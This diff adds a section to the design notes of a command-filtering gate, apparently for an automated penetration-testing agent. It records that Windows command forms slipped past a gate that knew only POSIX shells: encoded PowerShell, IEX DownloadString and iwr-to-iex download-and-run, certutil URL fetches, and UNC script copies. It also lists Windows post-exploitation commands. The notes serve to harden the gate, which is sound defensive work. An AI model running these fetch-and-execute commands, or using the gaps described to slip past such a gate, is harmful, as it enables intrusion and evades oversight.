@@ -129,6 +129,42 @@ ending in `.h`, and `dig @<in-scope> version.bind TXT`.
 Binding a listener to it is the correct thing to do, and without the exemption the
 gate blocked every listener that followed its own advice.
 
+## Dialects
+
+**A gate that knows one dialect fails OPEN on every other.**
+Indirection was recognised only in POSIX shells, so `powershell -enc <base64>`,
+`IEX (New-Object Net.WebClient).DownloadString($u)`, `iwr $t | iex`,
+`certutil -urlcache -f %URL%`, `for /f %i in (hosts.txt)` and
+`copy \\dc01\sysvol\x.ps1 .` all resolved to `untargeted` -- which is ALLOWED --
+while `base64 -d p.b64 | sh` resolved to `unverifiable`, which is blocked. Measured,
+not supposed. For SAFETY the rule is breadth: match every dialect's way of hiding
+a destination and accept the false positives. For MEASUREMENT it is the opposite:
+a classify rule that fires in the wrong dialect produces a wrong number, which is
+worse than no number.
+
+**A UNC path names a host in a position no URL rule looks at.**
+`copy \\dc01\sysvol\x.ps1 .` resolved to no host. An ADDRESS there was caught by
+the IPv4 safety net; a NAME was invisible.
+
+**`other` is subtracted before complexity is scored, so an unnamed surface
+shrinks the budget.** Windows post-exploitation commands -- `Get-ChildItem`,
+`whoami /priv`, `reg query`, `wmic` -- match no label, so a Windows phase scores
+LOW complexity and gets the SMALLEST per-hypothesis budget. This is the same
+defect that was found and fixed for Linux privilege escalation, still open on the
+other side. Adding a label is cheap; the cost of not adding one is a brake that
+tightens on the target type it cannot describe.
+
+**A Windows tooling failure reads as a clean run.** `command not found` is bash.
+Windows says `is not recognized as an internal or external command`, PowerShell
+says `The term '...' is not recognized as the name of a cmdlet`, and its errors
+carry `CategoryInfo` and `FullyQualifiedErrorId`. None of those match, so the
+result exits 0 with output and lands in `ran-clean`: counted as an experiment that
+ran. That is the measurement defect the evidence axis exists to prevent,
+reintroduced on the other platform.
+
+**The dialect belongs to the CHANNEL, not the asset.** One Windows host answers
+PowerShell over WinRM, cmd through an SMB exec, and either through a web shell.
+
 ## State
 
 **Defaults must be rebuilt per call, never shared.**
